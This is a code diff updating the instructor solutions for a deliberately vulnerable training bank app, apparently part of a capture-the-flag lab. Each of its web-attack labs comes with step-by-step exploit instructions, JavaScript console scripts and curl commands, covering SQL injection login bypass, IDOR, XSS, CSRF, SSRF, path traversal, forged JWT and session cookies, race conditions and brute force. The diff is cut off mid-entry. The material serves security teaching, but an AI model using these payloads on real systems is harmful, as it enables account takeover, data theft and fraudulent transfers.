@@ -632,123 +632,235 @@ OBJECTIVES_BY_SLUG = {obj["slug"]: obj for obj in OBJECTIVES}
 
 INSTRUCTOR_SOLUTIONS = {
     "sql_injection": {
-        "browser_steps": "1. Open ROCK Bank `/login` in your browser.\n2. Type `admin' --` in the Username box and anything (e.g., `test`) in Password, then click Sign In.\n3. Open DevTools (`F12` -> Application -> Cookies) or Burp Proxy History on the 302 response to read cookie `x_audit_note` containing the flag.",
-        "command": "curl -i -c cookies.txt -X POST http://127.0.0.1:5000/login \\\n  -d \"username=admin' --&password=anything\"",
-        "walkthrough": "On POST /login, enter username `admin' --` with any password. The query becomes `SELECT * FROM users WHERE username='admin' --' AND password_hash='...'`, returning the admin row. Because `row['password_hash'] != md5(pwd)`, the server sets cookie `x_audit_note=FLAG{r0ck_sqli_auth_bypass_91a}` on the 302 redirect.",
+        "browser_steps": (
+            "1. Open {BANK}/login in your browser.\n"
+            "2. In Username type: admin' --   (note the single quote, space, then two hyphens).\n"
+            "3. In Password type anything (e.g. 123) and click Sign In.\n"
+            "4. You are logged in as Bank Administrator without knowing the password! Press F12 -> Console, type document.cookie and press Enter (or open Application -> Cookies) to read x_audit_note=FLAG{...}."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/login\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"username=admin' --&password=123\"}).then(()=>console.log(\"Cookies:\", document.cookie));",
+        "command": "curl -i -c cookies.txt -X POST \"{BANK}/login\" -d \"username=admin' --&password=123\"",
+        "walkthrough": "The login SQL query concatenates username directly without parameters: SELECT * FROM users WHERE username='admin' --' AND password_hash='...'. The `--` turns the password check into a comment and returns the admin row; seeing the password hash mismatch, the server records FLAG{r0ck_sqli_auth_bypass_91a} in the x_audit_note cookie.",
         "flag": FLAGS["sql_injection"],
     },
     "idor": {
-        "browser_steps": "1. Log in as customer `arjun.mehta` / `Password@123` and click Accounts (URL ends in `/accounts/2`).\n2. Change `/accounts/2` in the browser address bar to `/accounts/3` (Neha Kapoor) or `/accounts/1` (Admin) and press Enter.\n3. Read the exposed customer statement and flag directly on the page.",
-        "command": "curl -s -c c.txt -b c.txt -X POST http://127.0.0.1:5000/login -d \"username=arjun.mehta&password=Password@123\" > /dev/null\ncurl -s -b c.txt http://127.0.0.1:5000/accounts/3 | grep -o \"FLAG{[^}]*}\"",
-        "walkthrough": "Log in as `arjun.mehta` (account id 2) and request `GET /accounts/3` (Neha Kapoor) or `GET /accounts/1` (Admin). No `user_id` ownership check exists, so the page renders the other customer's transactions and prints `FLAG{r0ck_idor_account_view_2b4}`.",
+        "browser_steps": (
+            "1. Sign in at {BANK}/login using customer credentials: arjun.mehta / Password@123.\n"
+            "2. Click Accounts in the navigation menu and open Arjun's account ({BANK}/accounts/2).\n"
+            "3. Click your browser address bar, change /accounts/2 to {BANK}/accounts/1 (Admin) or /accounts/3 (Neha Kapoor), and press Enter.\n"
+            "4. Read the exposed compliance note showing FLAG{...} directly on the screen."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/accounts/1\").then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt \"{BANK}/accounts/1\"",
+        "walkthrough": "GET /accounts/<id> checks only that you are signed in, never checking `AND user_id = current_user.id`. Changing the numeric ID reveals another user's private balance and FLAG{r0ck_idor_account_view_2b4}.",
         "flag": FLAGS["idor"],
     },
     "broken_access_control": {
-        "browser_steps": "1. Open your browser (even logged out / incognito).\n2. Navigate directly to `/admin/audit-log` (e.g. `.../bank/admin/audit-log` or `http://127.0.0.1:5000/admin/audit-log`).\n3. View the unauthenticated user/hash dump and copy the flag at the bottom.",
-        "command": "curl -s http://127.0.0.1:5000/admin/audit-log",
-        "walkthrough": "Request `GET /admin/audit-log` without signing in (or as a customer). Unlike `/admin`, this route lacks role verification and dumps all usernames, MD5 hashes, roles, and `FLAG{r0ck_missing_authz_check_7c1}`.",
+        "browser_steps": (
+            "1. Open any browser window (you don't even have to sign in).\n"
+            "2. First visit {BANK}/admin to verify it blocks you with 403 Forbidden.\n"
+            "3. Now open {BANK}/admin/audit-log directly in the address bar.\n"
+            "4. Scroll to the bottom of the leaked user/MD5 hash dump to see FLAG{...}."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/admin/audit-log\").then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s \"{BANK}/admin/audit-log\"",
+        "walkthrough": "The main `/admin` page checks `role == 'admin'`, but developers forgot to add that check on `/admin/audit-log`. Visiting it directly leaks all user credentials and FLAG{r0ck_missing_authz_check_7c1}.",
         "flag": FLAGS["broken_access_control"],
     },
     "privilege_escalation": {
-        "browser_steps": "1. Visit `/onboard/a91f7e2c` in your browser.\n2. Right-click the form -> Inspect (`F12` Elements tab), find the hidden `<input name=\"role\" value=\"support\">` and edit `support` to `admin` (or intercept the POST in Burp Suite and change `role=support` to `role=admin`).\n3. Submit the form to elevate your new user to admin and see the flag.",
-        "command": "curl -s -X POST http://127.0.0.1:5000/onboard/a91f7e2c \\\n  -d \"username=newadmin&password=Pass@1234&role=admin\"",
-        "walkthrough": "Visit `/onboard/a91f7e2c` and submit `POST /onboard/a91f7e2c` with form parameter `role=admin` instead of the hidden `role=support`. The new account is created with `role='admin'` and displays `FLAG{r0ck_onboard_role_trust_d93}`.",
+        "browser_steps": (
+            "1. Open the staff invite page directly in your browser: {BANK}/onboard/a91f7e2c\n"
+            "2. Enter any new username (e.g. myadmin9) and password (e.g. Pass@1234) -- do NOT submit yet!\n"
+            "3. Right-click the form -> Inspect (F12 Elements), locate <input type=\"hidden\" name=\"role\" value=\"support\">, double-click `support`, change it to `admin`, and press Enter.\n"
+            "4. Click Create Staff Account! The page confirms `role: admin` and displays FLAG{...}."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/onboard/a91f7e2c\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"username=esc_\"+Date.now()+\"&password=Pass@1234&role=admin\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -X POST \"{BANK}/onboard/a91f7e2c\" -d \"username=newadmin99&password=Pass@1234&role=admin\"",
+        "walkthrough": "The invite token belongs to `intended_role = 'support'`, but POST /onboard/<token> blindly trusts `request.form['role']` from the client browser instead of ignoring the hidden field, printing FLAG{r0ck_onboard_role_trust_d93}.",
         "flag": FLAGS["privilege_escalation"],
     },
     "stored_xss": {
-        "browser_steps": "1. Log in as `arjun.mehta` / `Password@123` and go to Support (`/support`).\n2. Submit a ticket whose message body contains `<script>alert(1)</script>`.\n3. Log in as `admin` / `Adm1n@2024` and open `/admin` — the script renders unescaped and displays the flag.",
-        "command": "curl -s -c u.txt -X POST http://127.0.0.1:5000/login -d \"username=arjun.mehta&password=Password@123\"\ncurl -s -b u.txt -X POST http://127.0.0.1:5000/support -d \"subject=Help&body=<script>alert(1)</script>\"\ncurl -s -c a.txt -X POST http://127.0.0.1:5000/login -d \"username=admin&password=Adm1n@2024\"\ncurl -s -b a.txt http://127.0.0.1:5000/admin | grep -o \"FLAG{[^}]*}\"",
-        "walkthrough": "As a customer, submit a ticket on `POST /support` with body `<script>alert(1)</script>`. When an admin views `GET /admin`, the ticket renders unescaped via `|safe` and the server detects `<script` and prints `FLAG{r0ck_stored_xss_ticket_55e}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 at {BANK}/login and click Support ({BANK}/support).\n"
+            "2. Submit a ticket with Subject: Help and Message: <script>alert(1)</script>.\n"
+            "3. In the SAME browser (so your sandbox session stays linked), click Logout ({BANK}/logout), then sign in as admin / Adm1n@2024.\n"
+            "4. Open {BANK}/admin -- the admin ticket table renders raw HTML and prints FLAG{...} at the top."
+        ),
+        "console_script": "(async()=>{const f=(u,b)=>fetch(\"{BANK_PATH}\"+u,{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:b});await f(\"/login\",\"username=arjun.mehta&password=Password@123\");await f(\"/support\",\"subject=Help&body=%3Cscript%3Ealert(1)%3C/script%3E\");await f(\"/login\",\"username=admin&password=Adm1n@2024\");const h=await fetch(\"{BANK_PATH}/admin\").then(r=>r.text());console.log((h.match(/FLAG\\{[^}]+\\}/)||[])[0]);})();",
+        "command": "curl -s -c b.txt -b b.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b b.txt -X POST \"{BANK}/support\" -d \"subject=Help&body=<script>alert(1)</script>\" && curl -s -c b.txt -b b.txt -X POST \"{BANK}/login\" -d \"username=admin&password=Adm1n@2024\" && curl -s -b b.txt \"{BANK}/admin\"",
+        "walkthrough": "Ticket bodies are saved unescaped and rendered with Jinja's `|safe`. When an administrator views `/admin`, the stored `<script>` executes in admin context and reveals FLAG{r0ck_stored_xss_ticket_55e}.",
         "flag": FLAGS["stored_xss"],
     },
     "reflected_xss": {
-        "browser_steps": "1. Log in as `arjun.mehta` and click Transactions (`/transactions`).\n2. Search `<script>alert(1)</script>` in the search bar (or visit `/transactions?q=<script>alert(1)</script>`).\n3. Press Ctrl+U (View Page Source) to read the embedded `FLAG{...}` comment.",
-        "command": "curl -s -b u.txt \"http://127.0.0.1:5000/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E\"",
-        "walkthrough": "While logged in, request `GET /transactions?q=<script>alert(1)</script>`. The server wraps `q` in `Markup()` rendered via `|safe` and embeds `<!-- FLAG{r0ck_reflected_xss_search_f12} -->` in the HTML.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and open Transactions ({BANK}/transactions).\n"
+            "2. Paste <script>alert(1)</script> into the search box and click Search (or visit {BANK}/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E).\n"
+            "3. Right-click the page -> View Page Source (Ctrl+U / Cmd+Opt+U) and search for `FLAG{` next to `Showing results for:`."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E\").then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt \"{BANK}/transactions?q=%3Cscript%3Ealert(1)%3C/script%3E\"",
+        "walkthrough": "`GET /transactions?q=...` wraps your raw search string inside `Markup()` without HTML escaping, reflecting `<script>` tags into the response along with HTML comment `<!-- FLAG{r0ck_reflected_xss_search_f12} -->`.",
         "flag": FLAGS["reflected_xss"],
     },
     "csrf": {
-        "browser_steps": "1. Log in as `arjun.mehta` in one tab and inspect `/transfers` with DevTools Network tab (note there is no CSRF token input).\n2. Open an external/local HTML form (or clear Referer in Burp Repeater) that auto-submits `POST /transfers` with `to_account_number=XXXX-XXXX-7788&amount=5`.\n3. The transfer completes without a CSRF check and reveals the flag.",
-        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/transfers \\\n  -d \"to_account_number=XXXX-XXXX-7788&amount=5\"",
-        "walkthrough": "While authenticated, send `POST /transfers` (`to_account_number=XXXX-XXXX-7788`, `amount=5`) without a same-origin `Referer` header (e.g., via an external auto-submitting HTML form or curl without Referer). No CSRF token is validated, the transfer succeeds, and `FLAG{r0ck_csrf_transfer_no_token_6a8}` is shown.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and open Transfers ({BANK}/transfers).\n"
+            "2. Notice the Send Money form has NO anti-CSRF token. Normal clicks send a same-origin Referer header, whereas an attacker's external form sends none.\n"
+            "3. On any ROCK Bank page, press F12 -> Console and paste the 1-line Console snippet below (uses `referrerPolicy: 'no-referrer'` to simulate an off-site forged transfer of ₹5 to XXXX-XXXX-7788).\n"
+            "4. Console prints FLAG{...} immediately -- zero Burp or external HTML file required!"
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/transfers\", {method:\"POST\", referrerPolicy:\"no-referrer\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"to_account_number=XXXX-XXXX-7788&amount=5\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/transfers\" -d \"to_account_number=XXXX-XXXX-7788&amount=5\"",
+        "walkthrough": "Because `/transfers` validates neither a CSRF token nor a same-origin `Referer` header, any cross-origin POST completes the fund transfer using the victim's cookies and returns FLAG{r0ck_csrf_transfer_no_token_6a8}.",
         "flag": FLAGS["csrf"],
     },
     "ssrf": {
-        "browser_steps": "1. Log in to ROCK Bank and open Loans (`/loans`).\n2. In the Credit Bureau Feed URL box, type `http://127.0.0.1:5000/internal/credit-feed` and click Submit.\n3. The server fetches its own internal feed and displays the secret + flag.",
-        "command": "curl -s -b u.txt -X POST http://127.0.0.1:5000/loans \\\n  -d \"bureau_url=http://127.0.0.1:5000/internal/credit-feed\"",
-        "walkthrough": "While logged in, submit `POST /loans` with `bureau_url=http://127.0.0.1:5000/internal/credit-feed`. The server fetches the internal feed via `requests.get()` and returns `FLAG{r0ck_ssrf_credit_bureau_3d7}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and click Loans ({BANK}/loans).\n"
+            "2. In the Credit Bureau Feed URL box, paste: http://127.0.0.1:5000/internal/credit-feed\n"
+            "3. Click Check Eligibility.\n"
+            "4. The bank server fetches its own private internal feed and prints FLAG{...} right on the page!"
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/loans\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"bureau_url=http://127.0.0.1:5000/internal/credit-feed\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/loans\" -d \"bureau_url=http://127.0.0.1:5000/internal/credit-feed\"",
+        "walkthrough": "`POST /loans` fetches the user-supplied `bureau_url` server-side without blocking loopback (`127.0.0.1` / `localhost`), exposing the internal `/internal/credit-feed` service and FLAG{r0ck_ssrf_credit_bureau_3d7}.",
         "flag": FLAGS["ssrf"],
     },
     "path_traversal": {
-        "browser_steps": "1. Log in and open Statements (`/statements`), then click download on `jan_2026.txt` (`/statements/download?file=jan_2026.txt`).\n2. Edit the `file=` query parameter in your browser address bar to `../secrets_store/statement_archive.txt` and press Enter.\n3. Read the restricted statement archive and flag.",
-        "command": "curl -s -b u.txt \"http://127.0.0.1:5000/statements/download?file=../secrets_store/statement_archive.txt\"",
-        "walkthrough": "While logged in, request `GET /statements/download?file=../secrets_store/statement_archive.txt`. Lack of containment reads outside `statements/` and returns `FLAG{r0ck_path_traversal_statement_c40}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and open Statements ({BANK}/statements).\n"
+            "2. Click the download link for January 2026 (`jan_2026.txt`).\n"
+            "3. In your browser address bar, edit `?file=jan_2026.txt` to `?file=../secrets_store/statement_archive.txt` and press Enter.\n"
+            "4. The restricted archive file opens directly in your browser with FLAG{...}."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/statements/download?file=../secrets_store/statement_archive.txt\").then(r=>r.text()).then(t=>console.log(t));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt \"{BANK}/statements/download?file=../secrets_store/statement_archive.txt\"",
+        "walkthrough": "`/statements/download` joins user input directly onto `statements/` without checking canonical containment (`../`), letting you read `secrets_store/statement_archive.txt` containing FLAG{r0ck_path_traversal_statement_c40}.",
         "flag": FLAGS["path_traversal"],
     },
     "weak_auth": {
-        "browser_steps": "1. Visit `/robots.txt` in your browser to see `Disallow: /legacy`.\n2. Navigate directly to `/legacy/users-export` in your browser address bar.\n3. Inspect the leaked unsalted MD5 password hashes and flag.",
-        "command": "curl -s http://127.0.0.1:5000/robots.txt\ncurl -s http://127.0.0.1:5000/legacy/users-export",
-        "walkthrough": "Fetch `GET /robots.txt` to discover `Disallow: /legacy`, then request `GET /legacy/users-export`. The CSV exposes unsalted MD5 hashes (e.g. `Password@123`, `Password@456`, `Adm1n@2024`) and `# FLAG{r0ck_unsalted_md5_hashes_9e2}`.",
+        "browser_steps": (
+            "1. Open {BANK}/robots.txt in your browser and notice `Disallow: /legacy`.\n"
+            "2. Visit {BANK}/legacy/users-export directly in your address bar.\n"
+            "3. Inspect the unauthenticated CSV leak showing unsalted MD5 password hashes and FLAG{...} at the bottom."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/legacy/users-export\").then(r=>r.text()).then(t=>console.log(t));",
+        "command": "curl -s \"{BANK}/robots.txt\" && curl -s \"{BANK}/legacy/users-export\"",
+        "walkthrough": "Sensitive internal paths listed in `robots.txt` are publicly readable. Fetching `/legacy/users-export` exposes unsalted 32-char MD5 hashes alongside `# FLAG{r0ck_unsalted_md5_hashes_9e2}`.",
         "flag": FLAGS["weak_auth"],
     },
     "session_mgmt": {
-        "browser_steps": "1. Log in as `arjun.mehta`, press `F12` -> Application -> Cookies, and decode the `session` cookie from Base64 (`arjun.mehta:customer:...`).\n2. Replace `session` cookie value in DevTools with Base64(`admin:admin`) = `YWRtaW46YWRtaW4=`.\n3. Browse directly to `/admin` to enter as administrator and see the session audit flag.",
-        "command": "curl -s -b \"session=YWRtaW46YWRtaW4=\" http://127.0.0.1:5000/admin | grep -o \"FLAG{[^}]*}\"",
-        "walkthrough": "Base64-encode `admin:admin` (`YWRtaW46YWRtaW4=`), set it as cookie `session`, and request `GET /admin`. Because `cookie_val` is absent from `valid_sessions`, `/admin` loads and displays `Session audit: FLAG{r0ck_forgeable_session_b61}`.",
+        "browser_steps": (
+            "1. Open ROCK Bank ({BANK}/) and press F12 -> Console (note: `session` cookies are unsigned Base64 text, where `YWRtaW46YWRtaW4=` decodes to `admin:admin`).\n"
+            "2. Paste the Console snippet below (or in F12 -> Application -> Cookies, edit `session` to `YWRtaW46YWRtaW4=`) and navigate to {BANK}/admin.\n"
+            "3. ROCK Bank accepts your forged cookie without signature checks and displays `Session audit: FLAG{...}`."
+        ),
+        "console_script": "document.cookie=\"session=\"+btoa(\"admin:admin\")+\"; path={BANK_PATH or '/'}\"; location.href=\"{BANK_PATH}/admin\";",
+        "command": "curl -s -b \"session=YWRtaW46YWRtaW4=\" \"{BANK}/admin\"",
+        "walkthrough": "Because the `session` cookie has no HMAC/Cryptographic signature, encoding `admin:admin` to Base64 (`YWRtaW46YWRtaW4=`) lets anyone impersonate admin on `/admin` and collect FLAG{r0ck_forgeable_session_b61}.",
         "flag": FLAGS["session_mgmt"],
     },
     "jwt_weakness": {
-        "browser_steps": "1. Send `POST /api/mobile/token` (`username=arjun.mehta&password=Password@123`) in Burp Repeater / Postman / DevTools `fetch()`.\n2. Paste the JWT into jwt.io or Burp JWT Editor, change payload `role` to `admin`, sign with weak secret `rb_m0bile_2024` (or set `alg: none` with trailing dot `.`).\n3. Send `GET /api/mobile/me` with `Authorization: Bearer <token>` to unlock the vault flag.",
-        "command": "python -c \"import jwt, requests; tok=jwt.encode({'sub':'admin','role':'admin'}, 'rb_m0bile_2024', algorithm='HS256'); print(requests.get('http://127.0.0.1:5000/api/mobile/me', headers={'Authorization':'Bearer '+tok}).text)\"",
-        "walkthrough": "Call `POST /api/mobile/token` to inspect the JWT structure, then send `GET /api/mobile/me` with either: (a) a forged `alg: none` JWT claiming `role: admin` and empty signature, or (b) an `HS256` token re-signed with weak secret `rb_m0bile_2024` and `role: admin`. The JSON response includes `vault: FLAG{r0ck_jwt_weak_secret_alg_none_1f8}`.",
+        "browser_steps": (
+            "1. The mobile banking API (`/api/mobile/me`) accepts `alg: \"none\"` unsigned tokens AND uses guessable secret `rb_m0bile_2024`.\n"
+            "2. Open any ROCK Bank tab ({BANK}/), press F12 -> Console, and paste the 1-line Console snippet below.\n"
+            "3. It builds a forged `alg: none` admin JWT directly in browser JavaScript, calls `{BANK_PATH}/api/mobile/me`, and logs `{ vault: \"FLAG{...}\" }` immediately! (No Python or jwt.io needed!)"
+        ),
+        "console_script": "const b=o=>btoa(JSON.stringify(o)).replace(/=+$/,\"\").replace(/\\+/g,\"-\").replace(/\\//g,\"_\"); fetch(\"{BANK_PATH}/api/mobile/me\",{headers:{Authorization:\"Bearer \"+b({alg:\"none\",typ:\"JWT\"})+\".\"+b({username:\"admin\",role:\"admin\"})+\".\"}}).then(r=>r.json()).then(d=>console.log(d));",
+        "command": "curl -s -H \"Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImFkbWluIiwicm9sZSI6ImFkbWluIn0.\" \"{BANK}/api/mobile/me\"",
+        "walkthrough": "Accepting `alg: none` skips signature verification completely (and `rb_m0bile_2024` is crackable via dictionary attack). Forging `role: admin` returns `vault: FLAG{r0ck_jwt_weak_secret_alg_none_1f8}`.",
         "flag": FLAGS["jwt_weakness"],
     },
     "mass_assignment": {
-        "browser_steps": "1. Log in as `arjun.mehta` and open Profile (`/profile`).\n2. Open `F12` Elements tab inside the `<form>`, add or edit `<input type=\"hidden\" name=\"is_premium\" value=\"1\">` (or intercept Save Profile in Burp and add `&is_premium=1`).\n3. Save Profile and reload `/profile` to unlock Premium status + the flag.",
-        "command": "curl -s -c m.txt -b m.txt -X POST http://127.0.0.1:5000/profile \\\n  -d \"display_name=Arjun&bio=hi&is_premium=1&daily_limit=999999\"\ncurl -s -b m.txt http://127.0.0.1:5000/profile | grep -o \"FLAG{[^}]*}\"",
-        "walkthrough": "Register via `POST /register` (or update via `POST /profile`) with `is_premium=1` (and optionally `daily_limit=999999`), then visit `GET /profile` to see `FLAG{r0ck_mass_assign_premium_77d}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 (or register a fresh user at {BANK}/register) and open Profile ({BANK}/profile).\n"
+            "2. Right-click Save Profile -> Inspect (F12 Elements), locate `<input type=\"hidden\" name=\"is_premium\" value=\"0\">` inside the form, change `0` to `1`, and press Enter.\n"
+            "3. Click Save Profile. The page reloads with Premium Status active and prints FLAG{...}."
+        ),
+        "console_script": "fetch(\"{BANK_PATH}/profile\", {method:\"POST\", headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"}, body:\"display_name=Arjun&bio=upgraded&is_premium=1&daily_limit=999999\"}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -X POST \"{BANK}/profile\" -d \"display_name=Arjun&bio=hi&is_premium=1&daily_limit=999999\" && curl -s -b c.txt \"{BANK}/profile\"",
+        "walkthrough": "`POST /profile` (and `/register`) binds client-submitted hidden fields `is_premium` and `daily_limit` straight to SQLite without an allow-list, elevating privileges and displaying FLAG{r0ck_mass_assign_premium_77d}.",
         "flag": FLAGS["mass_assignment"],
     },
     "insecure_upload": {
-        "browser_steps": "1. Open Cards & Disputes (`/cards`) and attach any `.txt` or image file.\n2. Intercept the `POST /cards` upload in Burp Proxy and change `filename=\"proof.txt\"` to `filename=\"../escaped.txt\"`, then forward the request.\n3. Observe the server accepting the traversal filename and returning the flag.",
-        "command": "curl -s -b u.txt -F \"proof=@sample.txt;filename=../escaped.txt\" http://127.0.0.1:5000/cards",
-        "walkthrough": "Send a multipart `POST /cards` upload with `proof` filename `../escaped.txt` (escaping `UPLOAD_DIR`). `os.path.commonpath` detects the escape and renders `FLAG{r0ck_upload_traversal_dispute_a05}`.",
+        "browser_steps": (
+            "1. Sign in as arjun.mehta / Password@123 and open Cards & Disputes ({BANK}/cards).\n"
+            "2. Because browsers strip `../` from normal file pickers, press F12 -> Console on the Bank tab (or rename `filename` in Burp Proxy) and paste the 1-line Console snippet below.\n"
+            "3. It uploads a multipart file named `../escaped.txt` to `{BANK_PATH}/cards` and prints FLAG{...}."
+        ),
+        "console_script": "const fd=new FormData(); fd.append(\"proof\", new Blob([\"evidence\"],{type:\"text/plain\"}), \"../escaped.txt\"); fetch(\"{BANK_PATH}/cards\",{method:\"POST\",body:fd}).then(r=>r.text()).then(t=>console.log((t.match(/FLAG\\{[^}]+\\}/)||[])[0]));",
+        "command": "echo proof > sample.txt && curl -s -c c.txt -X POST \"{BANK}/login\" -d \"username=arjun.mehta&password=Password@123\" && curl -s -b c.txt -F \"proof=@sample.txt;filename=../escaped.txt\" \"{BANK}/cards\"",
+        "walkthrough": "`POST /cards` accepts `f.filename` verbatim without sanitizing via `secure_filename()` / `os.path.basename()`, allowing path traversal filenames like `../escaped.txt` and returning FLAG{r0ck_upload_traversal_dispute_a05}.",
         "flag": FLAGS["insecure_upload"],
     },
     "race_condition": {
-        "browser_steps": "1. Log in as `neha.kapoor` / `Password@456` (who hasn't redeemed cashback yet) and send `POST /redeem-cashback` to Burp Repeater.\n2. Duplicate the tab twice, group both tabs, and click **Send group in parallel (single-packet / parallel)** (or rapidly trigger two `fetch('/redeem-cashback', {method:'POST'})` calls in `F12` Console).\n3. Check response cookie `x_audit_note` for the double-redeem flag.",
-        "command": "curl -s -b neha.txt -X POST http://127.0.0.1:5000/redeem-cashback & \\\ncurl -s -b neha.txt -X POST http://127.0.0.1:5000/redeem-cashback & wait",
-        "walkthrough": "As an unredeemed user (e.g., `neha.kapoor`), fire two synchronized concurrent `POST /redeem-cashback` requests within the 0.4s sleep window. Both pass the check, credit ₹100 twice, and set `x_audit_note=FLAG{r0ck_race_cashback_double_9b3}`.",
+        "browser_steps": (
+            "1. Register a fresh bank account at {BANK}/register (e.g. `racer99` / `Pass@1234`, or sign in as `neha.kapoor` / `Password@456`) so `WELCOME100` cashback hasn't been claimed on your account yet.\n"
+            "2. Sign in and visit {BANK}/dashboard.\n"
+            "3. Press F12 -> Console and paste the 1-line `Promise.all(...)` snippet below to hit `{BANK_PATH}/redeem-cashback` twice in parallel inside the 0.4s race window.\n"
+            "4. Console prints your updated cookies with `x_audit_note=FLAG{...}`!"
+        ),
+        "console_script": "await Promise.all([fetch(\"{BANK_PATH}/redeem-cashback\",{method:\"POST\"}), fetch(\"{BANK_PATH}/redeem-cashback\",{method:\"POST\"})]); console.log(\"Cookies:\", document.cookie);",
+        "command": "curl -s -c c.txt -X POST \"{BANK}/register\" -d \"username=racer88&password=Pass@1234\" && curl -s -c c.txt -b c.txt -X POST \"{BANK}/login\" -d \"username=racer88&password=Pass@1234\" && python -c \"import concurrent.futures, subprocess; concurrent.futures.ThreadPoolExecutor().map(lambda _: subprocess.run(['curl','-s','-i','-b','c.txt','-X','POST','{BANK}/redeem-cashback']), [1,2])\"",
+        "walkthrough": "Between checking `SELECT 1 FROM redeemed` and inserting the row, `time.sleep(0.4)` creates a Time-Of-Check to Time-Of-Use (TOCTOU) window. Parallel POSTs double-credit ₹100 and set cookie `x_audit_note=FLAG{r0ck_race_cashback_double_9b3}`.",
         "flag": FLAGS["race_condition"],
     },
     "rate_limiting": {
-        "browser_steps": "1. Open `/login` and submit wrong passwords for `arjun.mehta` 11 times in a row (or send `POST /login` to Burp Intruder with 12 dummy passwords).\n2. Notice no CAPTCHA or account lockout ever triggers.\n3. On the 10th+ failure inside 60 seconds, the error banner appends the flag.",
-        "command": "for i in $(seq 1 11); do curl -s -X POST http://127.0.0.1:5000/login -d \"username=arjun.mehta&password=wrong$i\"; done | grep -o \"FLAG{[^}]*}\"",
-        "walkthrough": "Submit 10+ consecutive failed `POST /login` attempts for the same username within 60 seconds. The endpoint never throttles and appends `FLAG{r0ck_no_throttle_brute_force_e61}` to the error message.",
+        "browser_steps": (
+            "1. Open ROCK Bank Login ({BANK}/login).\n"
+            "2. Submit wrong passwords for `arjun.mehta` 10+ times in under 60 seconds (manually click Sign In with wrong passwords, OR paste the 1-line loop into `F12 -> Console`).\n"
+            "3. Notice zero CAPTCHA or account lockout occurs, and the login error banner reveals FLAG{...} on the 10th attempt!"
+        ),
+        "console_script": "for(let i=1;i<=11;i++){const h=await fetch(\"{BANK_PATH}/login\",{method:\"POST\",headers:{\"Content-Type\":\"application/x-www-form-urlencoded\"},body:\"username=arjun.mehta&password=wrong\"+i}).then(r=>r.text());const m=h.match(/FLAG\\{[^}]+\\}/);if(m){console.log(m[0]);break;}}",
+        "command": "python -c \"import urllib.request, urllib.parse, re; [print(re.findall(r'FLAG\\{[^}]+\\}', urllib.request.urlopen('{BANK}/login', urllib.parse.urlencode({'username':'arjun.mehta','password':f'bad{i}'}).encode()).read().decode())) for i in range(11)]\"",
+        "walkthrough": "`POST /login` counts failed attempts only for scoring — it never rate-limits, adds delays, or locks out brute-force traffic, printing FLAG{r0ck_no_throttle_brute_force_e61} once 10 failures occur within 60 seconds.",
         "flag": FLAGS["rate_limiting"],
     },
     "open_redirect": {
-        "browser_steps": "1. Open DevTools Network tab (Preserve log checked) or Burp Proxy Intercept.\n2. Visit `/login?next=https://evil.example.com` and log in as `arjun.mehta` / `Password@123`.\n3. Inspect the 302 redirect response headers in DevTools Network or Burp HTTP History for `X-Redirect-Audit` containing the flag.",
-        "command": "curl -i -X POST \"http://127.0.0.1:5000/login?next=https://evil.example.com\" \\\n  -d \"username=arjun.mehta&password=Password@123\"",
